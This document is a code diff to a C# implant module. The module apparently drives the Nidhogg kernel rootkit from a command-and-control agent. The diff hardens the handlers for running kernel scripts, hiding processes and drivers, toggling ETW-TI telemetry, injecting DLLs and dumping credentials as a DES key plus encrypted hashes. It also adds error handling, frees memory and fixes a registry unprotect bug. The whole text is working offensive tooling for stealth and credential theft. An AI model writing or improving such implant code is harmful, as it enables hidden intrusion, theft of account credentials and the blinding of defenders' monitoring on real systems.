@@ -20,18 +20,37 @@ namespace Agent
         }
         public async Task Execute(ServerJob job)
         {
-            NidhoggArgs args = JsonSerializer.Deserialize<NidhoggArgs>(job.task.parameters);
+            NidhoggArgs? args;
+            try
+            {
+                args = JsonSerializer.Deserialize<NidhoggArgs>(job.task.parameters);
+            }
+            catch (Exception e)
+            {
+                this.messageManager.WriteLine($"Failed to parse arguments: {e.Message}", job.task.id, true, "error");
+                return;
+            }
+
+            if (args is null || string.IsNullOrWhiteSpace(args.command))
+            {
+                this.messageManager.WriteLine("Invalid or missing Nidhogg arguments.", job.task.id, true, "error");
+                return;
+            }
 
             try
             {
-                var nidhogg = new NidhoggApi();
-                //var nidhogg = new NidhoggApi("\\\\.\\NotNidhogg");
+                using var nidhogg = new NidhoggApi();
+                if (!nidhogg.IsConnected)
+                {
+                    this.messageManager.WriteLine(nidhogg.LastErrorMessage, job.task.id, true, "error");
+                    return;
+                }
+
                 await this.HandleNidhoggCommand(nidhogg, args, job.task.id);
             }
-            catch (NidhoggApiException e)
+            catch (Exception e)
             {
                 this.messageManager.WriteLine(e.Message, job.task.id, true, "error");
-                return;
             }
         }
 
@@ -127,25 +146,56 @@ namespace Agent
                     await this.NidhoggDllInjection(api, args, task_id);
                     break;
                 default:
+                    this.messageManager.WriteLine($"Unknown command: {args.command}", task_id, true, "error");
                     break;
             }
         }
 
         private async Task ExecuteNidhoggScript(NidhoggApi api, NidhoggArgs args, string task_id)
         {
-            byte[] fileData = Misc.Base64DecodeToByteArray(args.script);
+            if (string.IsNullOrWhiteSpace(args.script))
+            {
+                this.messageManager.WriteLine("Missing script payload.", task_id, true, "error");
+                return;
+            }
+
+            byte[] fileData;
+            try
+            {
+                fileData = Misc.Base64DecodeToByteArray(args.script);
+            }
+            catch (Exception e)
+            {
+                this.messageManager.WriteLine($"Failed to decode script: {e.Message}", task_id, true, "error");
+                return;
+            }
+
+            if (fileData.Length == 0)
+            {
+                this.messageManager.WriteLine("Script payload is empty.", task_id, true, "error");
+                return;
+            }
+
             IntPtr dataPtr = Marshal.AllocHGlobal(fileData.Length);
-            Marshal.Copy(fileData, 0, dataPtr, fileData.Length);
             NidhoggApi.NidhoggErrorCodes error;
-            error = api.ExecuteScript(dataPtr, (uint)fileData.Length);
-            Marshal.FreeHGlobal(dataPtr);
+            try
+            {
+                Marshal.Copy(fileData, 0, dataPtr, fileData.Length);
+                error = api.ExecuteScript(dataPtr, (uint)fileData.Length);
+            }
+            finally
+            {
+                if (dataPtr != IntPtr.Zero)
+                {
+                    Marshal.FreeHGlobal(dataPtr);
+                }
+            }
 
             if (error != NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS)
             {
                 this.messageManager.WriteLine($"Failed to execute script: {error}", task_id, true, "error");
                 return;
             }
-
 
             this.messageManager.WriteLine("Script executed succesfully", task_id, true);
         }
@@ -234,7 +284,6 @@ namespace Agent
             NidhoggApi.NidhoggErrorCodes err;
             if (hide)
             {
-                Console.WriteLine(args.id);
                 err = api.ProcessHide(args.id);
 
                 if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
@@ -430,7 +479,7 @@ namespace Agent
             }
             else
             {
-                err = api.RegistryProtectValue(args.path, args.value);
+                err = api.RegistryUnprotectValue(args.path, args.value);
 
                 if (!err.Equals(NidhoggApi.NidhoggErrorCodes.NIDHOGG_SUCCESS))
                 {
@@ -497,18 +546,6 @@ namespace Agent
             sb.AppendLine(enable ? "[+] Etwti enabled" : "[+] Etwti disabled");
 
             this.messageManager.WriteLine(sb.ToString(), task_id, true);
-        }
-        private async Task NidhoggListCallbacks(NidhoggApi api, string task_id, CallbackType type)
-        {
-            StringBuilder sb = new StringBuilder();
-            PsRoutinesList psRoutines = api.ListPsRoutines(type);
-            sb.AppendLine("[+] Callbacks:");
-
-            for (int i = 0; i < psRoutines.NumberOfRoutines; i++)
-            {
-                sb.AppendLine($"\tDriver Name: {psRoutines.Routines[i].DriverName}");
-                sb.AppendLine($"\tAddress: {psRoutines.Routines[i].CallbackAddress}\n");
-            }
         }
         private async Task NidhoggModifyDriverVisibility(NidhoggApi api, NidhoggArgs args, string task_id, bool hide)
         {
@@ -619,35 +656,59 @@ namespace Agent
             (credentials, desKey) = api.DumpCredentials();
             if (credentials == null)
             {
-                this.messageManager.WriteLine($"[-] Failed to dump credentials.", task_id, true, "error");
+                string detail = string.IsNullOrEmpty(api.LastErrorMessage) ? "Failed to dump credentials." : api.LastErrorMessage;
+                this.messageManager.WriteLine($"[-] {detail}", task_id, true, "error");
                 return;
             }
 
-            sb.AppendLine("[+] Des Key:");
-            byte[] dataBytes = new byte[desKey.Size];
-            Marshal.Copy(desKey.Data, dataBytes, 0, (int)desKey.Size);
-
-            foreach (byte b in dataBytes)
+            try
             {
-                sb.Append(b.ToString("X2"));
-                sb.Append(" ");
-            }
-            sb.AppendLine();
-            sb.AppendLine("[+] Credentials:");
-            foreach (Credentials credential in credentials)
-            {
-                currentUsername = Marshal.PtrToStringUni(credential.Username.Buffer);
-                sb.AppendLine($"Username: {currentUsername}");
-                currentDomain = Marshal.PtrToStringUni(credential.Domain.Buffer);
-                sb.AppendLine($"Domain: {currentDomain}");
-                currentEncryptedHash = Marshal.PtrToStringUni(credential.EncryptedHash.Buffer);
+                sb.AppendLine("[+] Des Key:");
+                byte[] dataBytes = new byte[desKey.Size];
+                if (desKey.Data != IntPtr.Zero && desKey.Size > 0)
+                {
+                    Marshal.Copy(desKey.Data, dataBytes, 0, (int)desKey.Size);
+                }
 
-                // Print encrypted hash as hex
-                byte[] hashBytes = Encoding.Unicode.GetBytes(currentEncryptedHash);
-                string hexString = BitConverter.ToString(hashBytes).Replace("-", " ");
-                sb.AppendLine($"Encrypted hash: {hexString}");
+                foreach (byte b in dataBytes)
+                {
+                    sb.Append(b.ToString("X2"));
+                    sb.Append(" ");
+                }
+                sb.AppendLine();
+                sb.AppendLine("[+] Credentials:");
+                foreach (Credentials credential in credentials)
+                {
+                    currentUsername = Marshal.PtrToStringUni(credential.Username.Buffer) ?? string.Empty;
+                    sb.AppendLine($"Username: {currentUsername}");
+                    currentDomain = Marshal.PtrToStringUni(credential.Domain.Buffer) ?? string.Empty;
+                    sb.AppendLine($"Domain: {currentDomain}");
+                    currentEncryptedHash = Marshal.PtrToStringUni(credential.EncryptedHash.Buffer) ?? string.Empty;
+
+                    // Print encrypted hash as hex
+                    byte[] hashBytes = Encoding.Unicode.GetBytes(currentEncryptedHash);
+                    string hexString = BitConverter.ToString(hashBytes).Replace("-", " ");
+                    sb.AppendLine($"Encrypted hash: {hexString}");
+                }
+                this.messageManager.WriteLine(sb.ToString(), task_id, true);
             }
-            this.messageManager.WriteLine(sb.ToString(), task_id, true);
+            finally
+            {
+                if (desKey.Data != IntPtr.Zero)
+                {
+                    Marshal.FreeHGlobal(desKey.Data);
+                }
+
+                foreach (Credentials credential in credentials)
+                {
+                    if (credential.Username.Buffer != IntPtr.Zero)
+                        Marshal.FreeHGlobal(credential.Username.Buffer);
+                    if (credential.Domain.Buffer != IntPtr.Zero)
+                        Marshal.FreeHGlobal(credential.Domain.Buffer);
+                    if (credential.EncryptedHash.Buffer != IntPtr.Zero)
+                        Marshal.FreeHGlobal(credential.EncryptedHash.Buffer);
+                }
+            }
         }
         //Add support for specifying the type
         private async Task NidhoggDllInjection(NidhoggApi api, NidhoggArgs args, string task_id)
